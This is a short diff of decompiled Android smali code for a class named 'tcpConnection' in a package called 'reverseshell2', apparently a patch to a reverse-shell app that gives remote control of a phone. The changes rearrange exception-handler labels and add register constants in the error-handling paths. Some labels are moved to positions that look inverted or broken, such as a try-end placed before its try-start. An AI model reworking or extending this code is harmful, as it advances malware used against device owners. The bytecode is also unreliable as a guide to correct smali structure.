@@ -367,6 +367,7 @@
     .local v10, "line":Ljava/lang/String;
     if-eqz v0, :cond_18
 
+    :try_end_2
     :try_start_all
     .line 104
     sget-object v0, Lcom/example/reverseshell2/tcpConnection;->TAG:Ljava/lang/String;
@@ -468,7 +469,6 @@
     invoke-virtual {v10, v0}, Ljava/lang/String;->matches(Ljava/lang/String;)Z
 
     move-result v0
-    :try_end_2
     .catch Ljava/lang/Exception; {:try_start_2 .. :try_end_2} :catch_4
 
     const-string v11, " "
@@ -1362,7 +1362,6 @@
     if-eqz v0, :cond_12
 
     .line 229
-    :try_start_9
     new-instance v0, Landroid/content/Intent;
 
     iget-object v3, v1, Lcom/example/reverseshell2/tcpConnection;->context:Landroid/content/Context;
@@ -1751,6 +1750,7 @@
     goto/16 :goto_3
 
     .line 272
+    :try_start_9
     :try_end_all
     .catch Ljava/lang/Exception; {:try_start_all .. :try_end_all} :catch_all
 
@@ -1802,6 +1802,10 @@
 
     move-object/from16 v2, v18
 
+    const/16 v11, 0x15
+
+    const/4 v12, 0x1
+
     goto/16 :goto_3
 
     :catch_err
@@ -1810,6 +1814,10 @@
     move-object/from16 v3, v17
 
     move-object/from16 v2, v18
+
+    const/16 v11, 0x15
+
+    const/4 v12, 0x1
 
     goto/16 :goto_3
 
